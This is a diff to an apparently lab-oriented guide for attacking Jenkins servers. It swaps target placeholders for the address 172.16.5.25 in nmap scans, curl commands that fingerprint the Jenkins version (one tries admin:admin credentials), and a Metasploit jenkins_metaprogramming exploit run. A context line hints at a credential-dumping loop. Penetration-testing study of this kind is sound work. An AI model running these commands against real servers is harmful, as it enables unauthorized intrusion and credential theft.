@@ -25,10 +25,10 @@ Exploit Jenkins automation servers to compromise the software supply chain and u
 
 ```bash
 # Comprehensive port and service scanning
-nmap -sV -sC -p 8080,8443,5000,50000 <TARGET_IP>
+nmap -sV -sC -p 8080,8443,5000,50000 172.16.5.25
 
 # Jenkins-specific Nmap scripts
-nmap --script http-enum -p 8080 <TARGET_IP>
+nmap --script http-enum -p 8080 172.16.5.25
 ```
 
 ## Manual
@@ -37,13 +37,13 @@ nmap --script http-enum -p 8080 <TARGET_IP>
 
 ```bash
 # Method 1: REST API (Most Reliable, often unauthenticated)
-curl -s -k "http://<TARGET_IP>:8080/api/json" | jq -r '.version'
+curl -s -k "http://172.16.5.25:8080/api/json" | jq -r '.version'
 
 # Method 2: Login Page Analysis
-curl -s "http://<TARGET_IP>:8080/login" | grep -oP 'Jenkins ver\. \K[0-9.]+'
+curl -s "http://172.16.5.25:8080/login" | grep -oP 'Jenkins ver\. \K[0-9.]+'
 
 # Method 3: System Info (Requires Auth)
-curl -s -k -u "admin:admin" "http://<TARGET_IP>:8080/systemInfo" | grep -i "Jenkins version"
+curl -s -k -u "admin:admin" "http://172.16.5.25:8080/systemInfo" | grep -i "Jenkins version"
 ```
 
 > [!CHECK]  
@@ -183,7 +183,7 @@ credentials.each { cred ->
 # Use Metasploit or specialized PoC scripts
 msfconsole -q
 use exploit/multi/http/jenkins_metaprogramming
-set RHOSTS <TARGET_IP>
+set RHOSTS 172.16.5.25
 set RPORT 8080
 run
 ```
